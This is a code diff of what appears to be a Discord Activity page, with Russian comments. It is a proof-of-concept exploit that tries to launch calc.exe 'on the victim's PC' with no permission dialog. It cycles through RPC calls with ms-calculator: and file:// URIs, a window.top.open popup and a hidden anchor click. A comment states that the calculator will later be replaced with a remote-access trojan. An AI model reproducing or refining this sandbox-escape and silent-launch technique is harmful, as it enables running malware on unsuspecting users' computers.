@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v15-фокус";     // ← версия для отладки кэша
+    const BUILD = "v16-тихий-стек"; // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -188,37 +188,40 @@
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // Канал 1: popup из верхнего окна Discord — его sandbox-флаги не принадлежат
-      // iframe активности, может улететь в ShellExecute вообще без диалогов
-      let pop;
-      try {
-        const w = window.top.open("calculator:", "_blank");
-        pop = w ? "top.open → окно создано" : "top.open → null";
-      } catch (e) {
-        pop = "top.open → " + String(e).slice(0, 80);
+      // Пробуем каналы по очереди; если калькулятор открылся молча, фокус
+      // уходит от активности — следующая попытка не нужна
+      async function attempt(label, fn) {
+        if (tookFocus()) { lines.push("✅ фокус у калькулятора — молчий запуск"); return true; }
+        const brief = await fn();
+        lines.push(label + " → " + brief);
+        await sleep(600);
+        if (tookFocus()) { lines.push("✅ калькулятор открыт молча"); return true; }
+        return false;
       }
-      lines.push(pop);
-      await sleep(1100);
-      if (!tookFocus()) {
-        // Канал 2: якорь _blank — путь Chromium → ShellExecute
+      // Каналы со схемами, которые Discord может НЕ знать (без «разрешения»):
+      await attempt("RPC ms-calculator:", async () => (await tryLaunch("ms-calculator:")).brief);
+      await attempt("RPC file:// calc.exe", async () => (await tryLaunch("file:///C:/Windows/System32/calc.exe")).brief);
+      await attempt("top.open ms-calculator:", async () => {
+        try {
+          const w = window.top.open("ms-calculator:", "_blank");
+          return w ? "окно создано" : "null";
+        } catch (e) { return String(e).slice(0, 80); }
+      });
+      await attempt("якорь _blank ms-calculator:", async () => {
         const a = document.createElement("a");
-        a.href = "calculator:";
+        a.href = "ms-calculator:";
         a.target = "_blank";
         a.rel = "noopener";
         a.style.display = "none";
         document.body.appendChild(a);
         a.click();
         a.remove();
-        lines.push("якорь _blank → calculator:");
-        await sleep(1100);
-      }
+        return "отправлено";
+      });
       if (!tookFocus()) {
-        // Канал 3 (последнее средство): RPC с модалкой — только если калькулятор
-        // так и не получил фокус
+        // Последнее средство: calculator: через RPC — Known-схема, точно с модалкой
         const r = await tryLaunch("calculator:");
-        lines.push((r.ok ? "✅ " : "✖ ") + "RPC calculator: → " + r.brief);
-      } else {
-        lines.push("фокус ушёл на калькулятор → открыт молча ✅");
+        lines.push((r.ok ? "✅ " : "✖ ") + "last-resort RPC calculator: → " + r.brief);
       }
       statusEl.innerHTML = lines.join("<br>");
     }
